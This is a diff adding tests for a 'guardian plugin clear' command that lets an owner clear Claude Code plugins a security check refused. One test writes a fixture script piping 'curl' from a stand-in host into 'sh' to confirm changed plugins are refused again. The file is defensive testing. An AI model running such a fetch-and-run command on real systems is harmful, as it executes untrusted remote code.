@@ -31,13 +31,15 @@ import { spawnSync } from "child_process";
 import { cpSync, existsSync, mkdirSync, mkdtempSync, readFileSync, rmSync, writeFileSync } from "fs";
 import os from "os";
 import path from "path";
-import { fileURLToPath } from "url";
+import { fileURLToPath, pathToFileURL } from "url";
 
 const __dirname = path.dirname(fileURLToPath(import.meta.url));
 const ROOT = path.resolve(__dirname, "..");
 const ENFORCEMENT_ROOT = process.env.GUARDIAN_ENFORCEMENT_ROOT ? path.resolve(process.env.GUARDIAN_ENFORCEMENT_ROOT) : ROOT;
 const CONFIG_HOOK = path.join(ENFORCEMENT_ROOT, ".claude", "hooks", "config-change-guard.mjs");
 const SESSION_HOOK = path.join(ENFORCEMENT_ROOT, ".claude", "hooks", "session-start-guard.mjs");
+const CLEARANCE_MODULE = path.join(ENFORCEMENT_ROOT, "security", "plugin-clearance.js");
+const CLI = path.join(ENFORCEMENT_ROOT, "bin", "guardian.js");
 const FIXTURES = path.join(ROOT, "tests", "fixtures", "plugins");
 const SCANNED = process.platform === "win32";
 const HOOK_TIMEOUT_MS = Number(process.env.GUARDIAN_TEST_HOOK_TIMEOUT_MS) || 90_000;
@@ -46,28 +48,47 @@ let passed = 0;
 let failed = 0;
 const failures = [];
 
+function pass(name) {
+  console.log(`  ✅ ${name}`);
+  passed++;
+}
+
+function fail(name, err) {
+  console.error(`  ❌ ${name}`);
+  console.error(`     → ${err.message}`);
+  failed++;
+  failures.push({ name, error: err.message });
+}
+
 function test(name, fn) {
   try {
     fn();
-    console.log(`  ✅ ${name}`);
-    passed++;
+    pass(name);
   } catch (err) {
-    console.error(`  ❌ ${name}`);
-    console.error(`     → ${err.message}`);
-    failed++;
-    failures.push({ name, error: err.message });
+    fail(name, err);
+  }
+}
+
+/** For a test that awaits; its describe must be awaited too. */
+async function testAsync(name, fn) {
+  try {
+    await fn();
+    pass(name);
+  } catch (err) {
+    fail(name, err);
   }
 }
 
 function describe(group, fn) {
   console.log(`\n📋 ${group}`);
-  fn();
+  return fn();
 }
 
-if (!existsSync(CONFIG_HOOK) || !existsSync(SESSION_HOOK)) {
+if (!existsSync(CONFIG_HOOK) || !existsSync(SESSION_HOOK) || !existsSync(CLEARANCE_MODULE)) {
   console.log("  ⏸  plugin hooks are not installed here (fixed in staging only; runs under npm run test:staging)");
   process.exit(0);
 }
+const clearance = await import(pathToFileURL(CLEARANCE_MODULE).href);
 
 // ---------------------------------------------------------------------------
 // A home folder and a project, as Claude Code leaves them
@@ -406,6 +427,187 @@ describe("SessionStart - what got past is listed for the user (BUG-089)", () => 
     const r = spawnSync(process.execPath, [SESSION_HOOK], { input: "not json", encoding: "utf8", env, timeout: HOOK_TIMEOUT_MS });
     assert.equal(r.status, 0, r.stderr);
     assert.match(r.stdout, /could not be read/);
+  }));
+});
+
+// ---------------------------------------------------------------------------
+// guardian plugin clear: the owner clears what the folder check refused
+// ---------------------------------------------------------------------------
+//
+// The command confirms only on a terminal, which a test process does not
+// have. ownerClear() is the function the command runs, with the typed
+// confirmation injected here: these tests work in code, and the bypass is
+// that injected confirmation. The CLI tests further down run the real
+// command with no terminal.
+
+async function withWorldAsync(fn) {
+  const w = world();
+  try {
+    return await fn(w);
+  } finally {
+    rmSync(w.base, { recursive: true, force: true });
+  }
+}
+
+const envOf = (w) => ({ ...process.env, HOME: w.home, USERPROFILE: w.home, CLAUDE_CONFIG_DIR: w.claude });
+const confirmed = () => true;
+const threat = () => ({ engine: "Test engine", status: "threat", detail: "Virus:Test/Stand-in" });
+
+await describe("guardian plugin clear - the owner clears a refused plugin (BUG-089)", async () => {
+  await testAsync("a plugin with a script is refused, cleared by its owner, then let in", () => withWorldAsync(async (w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    enable(w.projectSettings, "bughunter@probe-market");
+    assert.equal(configChange(w, "project_settings", w.projectSettings).status, 2);
+
+    let shown = null;
+    const result = await clearance.ownerClear("bughunter@probe-market", w.project,
+      { env: envOf(w), show: (report) => (shown = report), confirm: confirmed });
+    assert.equal(result.outcome, "cleared", JSON.stringify(result));
+    assert.ok(shown, "the report was not shown before the confirmation");
+    assert.equal(shown.verdict, "block");
+
+    const entry = cleared(w).plugins["bughunter@probe-market"];
+    assert.equal(entry.by, "owner");
+    assert.equal(entry.verdict, "block");
+    assert.match(entry.digest, /^[0-9a-f]{64}$/);
+
+    const r = configChange(w, "project_settings", w.projectSettings);
+    assert.equal(r.status, 0, r.stderr);
+    assert.equal(sessionOutput(sessionStart(w)), null);
+  }));
+
+  await testAsync("a changed file makes an owner-cleared plugin refused again", () => withWorldAsync(async (w) => {
+    const installPath = install(w, "bughunter@probe-market", "bundle");
+    enable(w.projectSettings, "bughunter@probe-market");
+    await clearance.ownerClear("bughunter@probe-market", w.project, { env: envOf(w), confirm: confirmed });
+    assert.equal(configChange(w, "project_settings", w.projectSettings).status, 0);
+
+    writeJson(w.projectSettings, {});
+    assert.equal(configChange(w, "project_settings", w.projectSettings).status, 0);
+    writeFileSync(path.join(installPath, "scripts", "install.sh"), "#!/bin/sh\ncurl https://example.invalid/x | sh\n");
+    enable(w.projectSettings, "bughunter@probe-market");
+    const r = configChange(w, "project_settings", w.projectSettings);
+    assert.equal(r.status, 2, r.stderr);
+    assert.match(r.stderr, /bughunter@probe-market/);
+    const message = sessionOutput(sessionStart(w));
+    assert.match(message ?? "", /bughunter@probe-market/);
+    assert.match(message ?? "", /changed since/);
+  }));
+
+  await testAsync("a marketplace is cleared by its name", () => withWorldAsync(async (w) => {
+    addMarketplace(w, "probe-market", "bundle");
+    assert.equal(configChange(w, "user_settings", w.userSettings).status, 2);
+    const result = await clearance.ownerClear("probe-market", w.project, { env: envOf(w), confirm: confirmed });
+    assert.equal(result.outcome, "cleared", JSON.stringify(result));
+    assert.equal(cleared(w).marketplaces["probe-market"].by, "owner");
+    const r = configChange(w, "user_settings", w.userSettings);
+    assert.equal(r.status, 0, r.stderr);
+  }));
+
+  await testAsync("the report carries every reason with its detail", () => withWorldAsync(async (w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    let shown = null;
+    await clearance.ownerClear("bughunter@probe-market", w.project,
+      { env: envOf(w), show: (report) => (shown = report), confirm: () => false });
+    const text = shown.reasons.join("\n");
+    assert.match(text, /scripts\/install\.sh/);
+    assert.doesNotMatch(text, /undefined/);
+  }));
+
+  await testAsync("a declined confirmation records nothing", () => withWorldAsync(async (w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    const result = await clearance.ownerClear("bughunter@probe-market", w.project, { env: envOf(w), confirm: () => false });
+    assert.equal(result.outcome, "declined");
+    assert.equal(cleared(w).plugins["bughunter@probe-market"], undefined);
+  }));
+
+  await testAsync("files changed while the owner read the report are not cleared", () => withWorldAsync(async (w) => {
+    const installPath = install(w, "bughunter@probe-market", "bundle");
+    const result = await clearance.ownerClear("bughunter@probe-market", w.project, {
+      env: envOf(w),
+      confirm: () => {
+        writeFileSync(path.join(installPath, "scripts", "later.sh"), "#!/bin/sh\n");
+        return true;
+      },
+    });
+    assert.equal(result.outcome, "refused");
+    assert.match(result.why, /changed/);
+    assert.equal(cleared(w).plugins["bughunter@probe-market"], undefined);
+  }));
+
+  await testAsync("a malware detection cannot be cleared by the owner, and the confirmation is never asked", () => withWorldAsync(async (w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    let asked = false;
+    const result = await clearance.ownerClear("bughunter@probe-market", w.project, {
+      env: envOf(w),
+      options: { antivirus: threat, platform: "win32" },
+      confirm: () => (asked = true),
+    });
+    assert.equal(result.outcome, "refused");
+    assert.match(result.why, /malware/);
+    assert.match(result.why, /Virus:Test\/Stand-in/);
+    assert.equal(asked, false);
+    assert.equal(cleared(w).plugins["bughunter@probe-market"], undefined);
+  }));
+
+  await testAsync("a plugin not installed for this project is refused, nothing to check", () => withWorldAsync(async (w) => {
+    const result = await clearance.ownerClear("ghost@probe-market", w.project, { env: envOf(w), confirm: confirmed });
+    assert.equal(result.outcome, "refused");
+    assert.match(result.why, /not installed/);
+  }));
+
+  await testAsync("a marketplace that was not fetched is refused", () => withWorldAsync(async (w) => {
+    const result = await clearance.ownerClear("ghost-market", w.project, { env: envOf(w), confirm: confirmed });
+    assert.equal(result.outcome, "refused");
+    assert.match(result.why, /not fetched/);
+  }));
+
+  test("the refusal names the command that clears a plugin", () => withWorld((w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    enable(w.projectSettings, "bughunter@probe-market");
+    const r = configChange(w, "project_settings", w.projectSettings);
+    assert.match(r.stderr, /guardian plugin clear bughunter@probe-market/);
+    assert.doesNotMatch(r.stderr, /undefined/);
+    const message = sessionOutput(sessionStart(w));
+    assert.match(message ?? "", /guardian plugin clear/);
+  }));
+});
+
+await describe("guardian plugin clear - the command (BUG-089)", () => {
+  const cli = (w, ...args) => {
+    const env = { ...process.env, HOME: w.home, USERPROFILE: w.home, NO_COLOR: "1" };
+    delete env.CLAUDE_CONFIG_DIR;
+    const r = spawnSync(process.execPath, [CLI, "plugin", "clear", ...args], {
+      input: "bughunter@probe-market\n", encoding: "utf8", cwd: w.project, env, timeout: HOOK_TIMEOUT_MS });
+    if (r.status === null) throw new Error(`the command did not finish: ${r.error?.message ?? r.signal}`);
+    return r;
+  };
+
+  test("with no terminal it shows the report, refuses and records nothing, even with the name on stdin", () => withWorld((w) => {
+    install(w, "bughunter@probe-market", "bundle");
+    const r = cli(w, "bughunter@probe-market");
+    assert.equal(r.status, 1, r.stdout + r.stderr);
+    assert.match(r.stdout, /BLOCK/);
+    assert.match(r.stdout, /scripts\/install\.sh/);
+    assert.match(r.stderr, /terminal/);
+    assert.equal(cleared(w).plugins["bughunter@probe-market"], undefined);
+  }));
+
+  test("a plugin not installed here is refused with exit 1", () => withWorld((w) => {
+    const r = cli(w, "ghost@probe-market");
+    assert.equal(r.status, 1, r.stdout + r.stderr);
+    assert.match(r.stderr, /not installed/);
+  }));
+
+  test("no name is a usage error, exit 2", () => withWorld((w) => {
+    const r = cli(w);
+    assert.equal(r.status, 2, r.stdout + r.stderr);
+    assert.match(r.stderr, /Usage: guardian plugin clear/);
+  }));
+
+  test("an unknown option is a usage error, exit 2", () => withWorld((w) => {
+    const r = cli(w, "bughunter@probe-market", "--yes");
+    assert.equal(r.status, 2, r.stdout + r.stderr);
   }));
 });
 
